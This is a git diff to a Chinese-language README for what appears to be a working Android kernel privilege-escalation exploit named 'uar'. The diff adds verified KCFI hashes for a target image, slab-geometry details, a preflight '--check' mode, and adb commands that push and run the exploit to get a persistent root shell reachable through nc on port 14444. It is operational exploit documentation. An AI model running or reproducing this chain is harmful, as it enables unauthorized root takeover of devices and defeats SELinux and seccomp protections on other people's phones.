@@ -46,6 +46,12 @@ listener 与 connected 之间的非法角色迁移。
 | 内核启用 binder | 用 `binder_proc` 的 kmalloc-1k 回收泄漏当前进程 `cred` 指针 |
 | KASAN/UBSAN/panic 配置严格 | 在第二次写完成后启用 tracefs kprobe 任意读，在每次 purge 前验证 stale OOO 节点确实被伪 sk_buff 占据 |
 
+已核对目标镜像：`skb_release_head_state` 的 `sk_buff->destructor` KCFI
+期望哈希为 `0x121b693e`，`sock_ofree` 函数入口哈希同为 `0x121b693e`；
+`commit_creds` 入口哈希为 `0x1fd6e2d6`，因此不能直接当 destructor 调用。
+`skb_init` 以 size 504、flags `0x110` 创建 `skbuff_fclone_cache`，与
+512 B slab 几何一致。
+
 无 `commit_creds` 调用，无模块加载依赖，不依赖 KernelSU/管理器。
 
 ## 3. 完整链路
@@ -112,6 +118,9 @@ adb push uar /data/local/tmp/uar
 adb push uar_profile.json /data/local/tmp/uar_profile.json
 adb shell chmod 755 /data/local/tmp/uar
 
+# 先跑非破坏性预检（不触发漏洞，不启动竞态）
+adb shell /data/local/tmp/uar --profile /data/local/tmp/uar_profile.json --check
+
 # 交互式：成功后当前 adb shell 变成 root shell（离开 shell 后 keeper 仍存活）
 adb shell /data/local/tmp/uar --profile /data/local/tmp/uar_profile.json
 
@@ -127,6 +136,11 @@ nc 127.0.0.1 14444
 ```
 
 也可以使用 `tools/run_143204.sh {push|shell|cmd '...'|serve [port]}`。
+
+`--check` 会核对：CPU 数量、`Seccomp: 0`、SELinux enforce 可读、
+`/dev/binder` 可打开、`skbuff_fclone_cache` / `kmalloc-1k` / `kmalloc-2k`
+的 slab 几何、`RLIMIT_NOFILE`、`pipe-max-size`、tracefs 入口和
+`/data/local/tmp` 可写性。输出 `PREFLIGHT_OK` 后再跑正式利用链。
 
 成功时日志包含：
 
